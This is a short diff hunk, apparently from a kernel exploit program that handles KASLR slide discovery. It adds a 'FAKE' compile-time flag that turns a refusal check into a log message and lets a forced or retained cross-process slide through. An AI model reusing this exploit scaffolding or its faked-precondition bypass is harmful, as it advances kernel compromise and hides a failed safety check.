@@ -451,12 +451,18 @@ int run_exploit(int argc, char **argv) {
                kaslr_base, kaslr_slide, slide_p0_offset);
     return 0;
   }
-#if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
+  
+  #if defined(APP_REQUIRE_FRESH_P0_SESSION) && APP_REQUIRE_FRESH_P0_SESSION
 #ifndef APP_FORCED_SLIDE_P0_OFFSET
   if (!slide_p0_session_fresh) {
+#if defined(FAKE_APP_REQUIRE_FRESH_P0_SESSION) && FAKE_APP_REQUIRE_FRESH_P0_SESSION
+    pr_info("fake fresh session enabled; allowing forced or retained "
+            "cross-process slide\n");
+#else
     pr_error("full route requires P0 discovery in the current exploit process; "
              "refusing forced or retained cross-process slide\n");
     return 1;
+#endif
   }
 #endif
 #endif
